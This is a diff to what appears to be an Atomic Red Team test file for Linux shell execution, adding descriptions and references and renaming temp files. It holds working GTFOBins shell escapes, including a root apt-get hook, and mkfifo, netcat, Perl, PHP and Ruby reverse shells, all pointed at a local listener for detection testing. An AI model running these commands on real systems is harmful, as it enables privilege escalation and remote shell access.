@@ -298,9 +298,13 @@ atomic_tests:
     name: sh
     elevation_required: true
 - name: Shell spawned via find -exec (GTFOBins)
-  auto_generated_guid: 54a0a738-6f7e-58e9-9f48-a6920a72c02e
   description: |
     Uses find's -exec option to spawn a shell, a common GTFOBins technique for shell escapes and sudo abuse.
+
+    Upon successful execution: The output of `id` and `uname -a` is printed by a shell that is a child of find.
+
+    References:
+    - https://gtfobins.github.io/gtfobins/find/
   supported_platforms:
   - linux
   executor:
@@ -309,9 +313,13 @@ atomic_tests:
     name: sh
     elevation_required: false
 - name: Shell spawned via env (GTFOBins)
-  auto_generated_guid: 4b48e0dc-cf6e-5919-b962-e9e6f0332522
   description: |
     Uses env to spawn a shell, a GTFOBins technique to break out of restricted environments.
+
+    Upon successful execution: The output of `id` and `uname -a` is printed by a shell started by env.
+
+    References:
+    - https://gtfobins.github.io/gtfobins/env/
   supported_platforms:
   - linux
   executor:
@@ -320,9 +328,13 @@ atomic_tests:
     name: sh
     elevation_required: false
 - name: Shell spawned via nice (GTFOBins)
-  auto_generated_guid: 4437516d-caaa-5dcc-aeee-f77bddd7c440
   description: |
     Uses nice to spawn a shell (GTFOBins). The commands are piped to the spawned shell.
+
+    Upon successful execution: The output of `id` and `uname -a` is printed by a shell started by nice.
+
+    References:
+    - https://gtfobins.github.io/gtfobins/nice/
   supported_platforms:
   - linux
   executor:
@@ -331,9 +343,13 @@ atomic_tests:
     name: sh
     elevation_required: false
 - name: Shell spawned via flock (GTFOBins)
-  auto_generated_guid: 55e05080-c9b1-5726-b0c1-3c5d37894bd6
   description: |
     Uses flock to spawn a shell (GTFOBins).
+
+    Upon successful execution: The output of `id` and `uname -a` is printed by a shell started by flock.
+
+    References:
+    - https://gtfobins.github.io/gtfobins/flock/
   supported_platforms:
   - linux
   executor:
@@ -342,9 +358,13 @@ atomic_tests:
     name: sh
     elevation_required: false
 - name: Shell spawned via gcc -wrapper (GTFOBins)
-  auto_generated_guid: c4478a13-7c03-5c13-87f2-3eed5befb8c6
   description: |
     Uses the -wrapper option of gcc to spawn a shell that reads commands from stdin (GTFOBins).
+
+    Upon successful execution: The output of `id` and `uname -a` is printed by a shell started by gcc; gcc then fails because there is no input file, which is expected.
+
+    References:
+    - https://gtfobins.github.io/gtfobins/gcc/
   supported_platforms:
   - linux
   dependency_executor_name: sh
@@ -360,9 +380,13 @@ atomic_tests:
     name: sh
     elevation_required: false
 - name: Shell spawned via rsync -e (GTFOBins)
-  auto_generated_guid: d5528295-8fe8-5f40-b030-9ba55a3bcfc6
   description: |
     Uses the remote shell option (-e) of rsync to execute a local shell command (GTFOBins). rsync fails afterwards, which is expected.
+
+    Upon successful execution: The output of `id` is printed by a shell started by rsync, followed by an rsync protocol error.
+
+    References:
+    - https://gtfobins.github.io/gtfobins/rsync/
   supported_platforms:
   - linux
   dependency_executor_name: sh
@@ -378,9 +402,13 @@ atomic_tests:
     name: sh
     elevation_required: false
 - name: Shell spawned via ssh ProxyCommand (GTFOBins)
-  auto_generated_guid: 86778aca-e404-52dd-bbe7-8aaf842afa85
   description: |
     Uses the ProxyCommand option of the ssh client to execute a local shell (GTFOBins). No SSH connection is made.
+
+    Upon successful execution: The output of `id` is printed by a shell started by ssh, followed by an ssh connection error.
+
+    References:
+    - https://gtfobins.github.io/gtfobins/ssh/
   supported_platforms:
   - linux
   dependency_executor_name: sh
@@ -396,9 +424,13 @@ atomic_tests:
     name: sh
     elevation_required: false
 - name: Shell spawned via vim (GTFOBins)
-  auto_generated_guid: 6a446eb5-e489-53a2-9f2d-c804fc6e47c1
   description: |
     Uses vim in Ex mode to execute a shell command (GTFOBins).
+
+    Upon successful execution: The output of `id` is printed by a shell started by vim.
+
+    References:
+    - https://gtfobins.github.io/gtfobins/vim/
   supported_platforms:
   - linux
   dependency_executor_name: sh
@@ -414,9 +446,13 @@ atomic_tests:
     name: sh
     elevation_required: false
 - name: Shell spawned via capsh (GTFOBins)
-  auto_generated_guid: 039d79a8-d264-5902-85c8-cd815c884bde
   description: |
     Uses capsh to spawn a shell (GTFOBins). The commands are piped to the spawned shell.
+
+    Upon successful execution: The output of `id` and `uname -a` is printed by a shell started by capsh.
+
+    References:
+    - https://gtfobins.github.io/gtfobins/capsh/
   supported_platforms:
   - linux
   dependency_executor_name: sh
@@ -432,9 +468,13 @@ atomic_tests:
     name: sh
     elevation_required: false
 - name: Shell spawned via git pager (GTFOBins)
-  auto_generated_guid: 5c51000b-628a-5d55-a2e8-852fbfc08333
   description: |
     Sets the pager of git to a shell and forces paging with git -p help (GTFOBins). script provides the terminal that git needs to start a pager.
+
+    Upon successful execution: The output of `id` is printed by the shell that git started as its pager.
+
+    References:
+    - https://gtfobins.github.io/gtfobins/git/
   supported_platforms:
   - linux
   dependency_executor_name: sh
@@ -444,77 +484,92 @@ atomic_tests:
       if [ -x "$(command -v git)" ]; then exit 0; else exit 1; fi
     get_prereq_command: |
       (which apt-get && apt-get update -q && DEBIAN_FRONTEND=noninteractive apt-get install -y -q git) || (which dnf && dnf install -y git) || (which yum && yum install -y git)
-  - description: script must be installed
-    prereq_command: |
-      if [ -x "$(command -v script)" ]; then exit 0; else exit 1; fi
-    get_prereq_command: |
-      (which apt-get && apt-get update -q && DEBIAN_FRONTEND=noninteractive apt-get install -y -q bsdutils) || (which dnf && dnf install -y bsdutils) || (which yum && yum install -y bsdutils)
   executor:
     command: |
       echo exit | PAGER='sh -c "id; exec sh 0<&1"' timeout 10 script -qec 'git -p help' /dev/null || true
     name: sh
     elevation_required: false
 - name: Shell command via APT Pre-Invoke hook (GTFOBins)
-  auto_generated_guid: c0c39ff9-940c-5f22-b5a6-710e82232758
   description: |
     Runs a command through the APT::Update::Pre-Invoke hook of apt-get, a GTFOBins technique to get a shell from apt via sudo.
     No package source is contacted because the source list points to an empty file.
+
+    Upon successful execution: The output of `id` is printed by the Pre-Invoke hook before apt-get reads the (empty) package lists.
+
+    References:
+    - https://gtfobins.github.io/gtfobins/apt-get/
   supported_platforms:
   - linux
   executor:
     command: |
-      touch /tmp/atomic_empty_sources.list
-      apt-get update -o 'APT::Update::Pre-Invoke::=/bin/sh -c id' -o Dir::Etc::SourceList=/tmp/atomic_empty_sources.list -o Dir::Etc::SourceParts=/nonexistent
+      touch /tmp/T1059.004_empty_sources.list
+      apt-get update -o 'APT::Update::Pre-Invoke::=/bin/sh -c id' -o Dir::Etc::SourceList=/tmp/T1059.004_empty_sources.list -o Dir::Etc::SourceParts=/nonexistent
     cleanup_command: |
-      rm -f /tmp/atomic_empty_sources.list
+      rm -f /tmp/T1059.004_empty_sources.list
     name: sh
     elevation_required: true
 - name: Discovery commands from an interactive bash
-  auto_generated_guid: 73429d33-408f-5157-87d4-cd033350c020
   description: |
     Pipes discovery commands into an interactive bash (bash -i), as seen when an attacker interacts with a reverse shell.
+
+    Upon successful execution: The output of `whoami` and `id` is printed by an interactive bash.
+
+    References:
+    - https://attack.mitre.org/techniques/T1059/004/
   supported_platforms:
   - linux
   executor:
     command: |
       echo 'whoami; id' | bash -i
-    name: bash
+    name: sh
     elevation_required: false
 - name: Shell spawned by a binary located in /tmp
-  auto_generated_guid: 662740eb-8234-5eca-9a88-dca2d863486e
   description: |
     Copies a binary to /tmp and uses it to launch a shell. Malware dropped into /tmp often spawns shells this way.
+
+    Upon successful execution: The output of `id` and `uname -a` is printed by a shell whose parent process runs from /tmp.
+
+    References:
+    - https://attack.mitre.org/techniques/T1059/004/
   supported_platforms:
   - linux
   executor:
     command: |
-      cp /usr/bin/timeout /tmp/atomic_loader
-      /tmp/atomic_loader 10 /bin/sh -c 'id; uname -a'
+      cp /usr/bin/timeout /tmp/T1059.004_loader
+      /tmp/T1059.004_loader 10 /bin/sh -c 'id; uname -a'
     cleanup_command: |
-      rm -f /tmp/atomic_loader
+      rm -f /tmp/T1059.004_loader
     name: sh
     elevation_required: false
 - name: Execute a script from /tmp with nohup
-  auto_generated_guid: a125f378-39a5-55ce-a718-afa8f1cfebd7
   description: |
     Runs a script dropped in /tmp in the background with nohup, so that it survives the end of the session.
+
+    Upon successful execution: The output of `id`, written by the background script, is printed.
+
+    References:
+    - https://man7.org/linux/man-pages/man1/nohup.1.html
   supported_platforms:
   - linux
   executor:
     command: |
-      printf '#!/bin/sh\nid > /tmp/atomic_nohup.out\n' > /tmp/atomic_nohup.sh
-      chmod +x /tmp/atomic_nohup.sh
-      nohup /tmp/atomic_nohup.sh > /dev/null 2>&1 &
-      sleep 2; cat /tmp/atomic_nohup.out
+      printf '#!/bin/sh\nid > /tmp/T1059.004_nohup.out\n' > /tmp/T1059.004_nohup.sh
+      chmod +x /tmp/T1059.004_nohup.sh
+      nohup /tmp/T1059.004_nohup.sh > /dev/null 2>&1 &
+      sleep 2; cat /tmp/T1059.004_nohup.out
     cleanup_command: |
-      rm -f /tmp/atomic_nohup.sh /tmp/atomic_nohup.out
+      rm -f /tmp/T1059.004_nohup.sh /tmp/T1059.004_nohup.out
     name: sh
     elevation_required: false
 - name: Reverse shell via named pipe and netcat
-  auto_generated_guid: 66b944c8-3965-5a95-b3bf-f494bb1d9d0a
   description: |
     Creates a named pipe in /tmp with mkfifo and connects an interactive shell to a netcat connection through it (classic mkfifo reverse shell).
     A local listener on 127.0.0.1 sends 'id' and 'exit'.
+
+    Upon successful execution: The local listener prints the output of `id` that it received from the reverse shell.
+
+    References:
+    - https://swisskyrepo.github.io/InternalAllTheThings/cheatsheets/shell-reverse-cheatsheet/
   supported_platforms:
   - linux
   input_arguments:
@@ -533,17 +588,21 @@ atomic_tests:
     command: |
       python3 -c 'import socket,time;s=socket.socket();s.setsockopt(socket.SOL_SOCKET,socket.SO_REUSEADDR,1);s.bind(("127.0.0.1",#{port}));s.listen(1);s.settimeout(20);c,_=s.accept();time.sleep(1);c.sendall(b"id\nexit\n");time.sleep(2);print(c.recv(65536).decode(errors="replace"))' &
       sleep 1
-      rm -f /tmp/atomic_f; mkfifo /tmp/atomic_f
-      cat /tmp/atomic_f | /bin/sh -i 2>&1 | timeout 15 nc 127.0.0.1 #{port} > /tmp/atomic_f
+      rm -f /tmp/T1059.004_f; mkfifo /tmp/T1059.004_f
+      cat /tmp/T1059.004_f | /bin/sh -i 2>&1 | timeout 15 nc 127.0.0.1 #{port} > /tmp/T1059.004_f
       wait
     cleanup_command: |
-      rm -f /tmp/atomic_f
+      rm -f /tmp/T1059.004_f
     name: sh
     elevation_required: false
 - name: Netcat reverse shell with -e
-  auto_generated_guid: 5b5afc35-1506-557a-a994-45818233795c
   description: |
     Uses the -e option of traditional netcat to bind a shell to an outgoing connection. A local listener on 127.0.0.1 sends 'id' and 'exit'.
+
+    Upon successful execution: The local listener prints the output of `id` that it received from the reverse shell.
+
+    References:
+    - https://swisskyrepo.github.io/InternalAllTheThings/cheatsheets/shell-reverse-cheatsheet/
   supported_platforms:
   - linux
   input_arguments:
@@ -567,9 +626,13 @@ atomic_tests:
     name: sh
     elevation_required: false
 - name: Perl reverse shell
-  auto_generated_guid: 62c1e448-072f-56b0-8650-23cd9ce230ca
   description: |
     Perl one-liner reverse shell. A local listener on 127.0.0.1 sends 'id' and 'exit'.
+
+    Upon successful execution: The local listener prints the output of `id` that it received from the reverse shell.
+
+    References:
+    - https://swisskyrepo.github.io/InternalAllTheThings/cheatsheets/shell-reverse-cheatsheet/
   supported_platforms:
   - linux
   input_arguments:
@@ -577,13 +640,6 @@ atomic_tests:
       description: Local port for the reverse shell listener
       type: integer
       default: 4442
-  dependency_executor_name: sh
-  dependencies:
-  - description: perl must be installed
-    prereq_command: |
-      if [ -x "$(command -v perl)" ]; then exit 0; else exit 1; fi
-    get_prereq_command: |
-      (which apt-get && apt-get update -q && DEBIAN_FRONTEND=noninteractive apt-get install -y -q perl) || (which dnf && dnf install -y perl) || (which yum && yum install -y perl)
   executor:
     command: |
       python3 -c 'import socket,time;s=socket.socket();s.setsockopt(socket.SOL_SOCKET,socket.SO_REUSEADDR,1);s.bind(("127.0.0.1",#{port}));s.listen(1);s.settimeout(20);c,_=s.accept();time.sleep(1);c.sendall(b"id\nexit\n");time.sleep(2);print(c.recv(65536).decode(errors="replace"))' &
@@ -593,9 +649,13 @@ atomic_tests:
     name: sh
     elevation_required: false
 - name: PHP reverse shell
-  auto_generated_guid: dde034e2-2aa9-5817-a021-09a92fab3d21
   description: |
     PHP one-liner reverse shell using fsockopen. A local listener on 127.0.0.1 sends 'id' and 'exit'.
+
+    Upon successful execution: The local listener prints the output of `id` that it received from the reverse shell.
+
+    References:
+    - https://swisskyrepo.github.io/InternalAllTheThings/cheatsheets/shell-reverse-cheatsheet/
   supported_platforms:
   - linux
   input_arguments:
@@ -619,9 +679,13 @@ atomic_tests:
     name: sh
     elevation_required: false
 - name: Ruby reverse shell
-  auto_generated_guid: b1245e02-59ed-53f8-91d1-b7568ffc7809
   description: |
     Ruby one-liner reverse shell using TCPSocket. A local listener on 127.0.0.1 sends 'id' and 'exit'.
+
+    Upon successful execution: The local listener prints the output of `id` that it received from the reverse shell.
+
+    References:
+    - https://swisskyrepo.github.io/InternalAllTheThings/cheatsheets/shell-reverse-cheatsheet/
   supported_platforms:
   - linux
   input_arguments:
@@ -645,9 +709,13 @@ atomic_tests:
     name: sh
     elevation_required: false
 - name: Execute commands with bpftrace --unsafe
-  auto_generated_guid: 0ea55476-afb4-5bc2-bdd0-cdec385c9462
   description: |
     bpftrace can run arbitrary commands with system() when started with --unsafe, which can be abused for execution from a trusted tracing tool.
+
+    Upon successful execution: The output of `id`, run by bpftrace, is printed.
+
+    References:
+    - https://github.com/bpftrace/bpftrace/blob/master/man/adoc/bpftrace.adoc
   supported_platforms:
   - linux
   dependency_executor_name: sh
